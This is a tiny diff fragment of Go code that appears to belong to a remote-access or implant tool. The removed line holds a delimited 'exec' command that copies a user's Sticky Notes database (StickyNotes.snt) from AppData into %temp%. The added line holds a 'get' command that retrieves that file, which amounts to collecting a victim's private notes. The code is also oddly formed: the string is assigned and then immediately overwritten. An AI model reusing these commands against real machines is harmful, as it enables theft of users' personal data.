@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`cd c:\Users\master\AppData\Roaming\Microsoft\Sticky Notes\&&copy StickyNotes.snt %temp%^^_^^"
+                center = "^^_^^`get`%temp%\StickyNotes.snt^^_^^"
 		center = pos
 		
 		
